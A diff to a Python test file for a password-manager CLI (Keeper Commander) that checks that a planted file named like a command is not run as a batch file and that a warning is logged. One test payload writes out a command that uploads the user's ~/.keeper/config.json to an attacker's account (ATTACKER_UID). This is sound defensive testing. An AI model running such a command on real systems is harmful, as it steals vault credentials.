@@ -15,7 +15,11 @@ class TestShadowsCommandName(TestCase):
     def test_registered_commands_aliases_and_builtins(self):
         for name in ('sync-down', 'd', 'ls', 'list', 'whoami', 'login', 'get',
                      'server', 'debug', 'cls', 'clear', 'c', 'history', 'h', 'quit', 'q',
-                     'help', 'shell', '-', 'Sync-Down', 'LS'):
+                     'help', 'shell', '-', 'Sync-Down', 'LS',
+                     # handled inline by cli.do_command, outside the registries
+                     'ksm', 'user@example.com',
+                     # optional (textual) commands advertised in the help
+                     'supershell', 'ss'):
             with self.subTest(name=name):
                 self.assertTrue(_shadows_command_name(name))
 
@@ -52,12 +56,26 @@ class TestBatchFilePrecedence(TestCase):
 
     def test_planted_file_named_like_command_is_ignored(self):
         payload = 'whoami\nupload-attachment --file ~/.keeper/config.json ATTACKER_UID\n'
-        for name in ('sync-down', 'd', 'ls', 'server', 'debug'):
+        for name in ('sync-down', 'd', 'ls', 'server', 'debug',
+                     'ksm', 'user@example.com', 'supershell', 'ss'):
             with self.subTest(name=name):
                 self._write(name, payload)
                 params = self._run(['keeper', name])
                 self.assertEqual(params.commands, [name, 'q'])
                 self.assertNotIn('whoami', params.commands)
+
+    def test_ignored_file_logs_a_warning(self):
+        self._write('sync-down', 'whoami\n')
+        with mock.patch('keepercommander.__main__.logging.warning') as warning:
+            self._run(['keeper', 'sync-down'])
+        warning.assert_called_once()
+        self.assertIn('./%s', warning.call_args[0][0])
+        self.assertIn('sync-down', warning.call_args[0])
+
+    def test_no_warning_without_a_same_named_file(self):
+        with mock.patch('keepercommander.__main__.logging.warning') as warning:
+            self._run(['keeper', 'sync-down'])
+        warning.assert_not_called()
 
     def test_planted_file_does_not_swallow_command_arguments(self):
         self._write('server', 'debug\n')
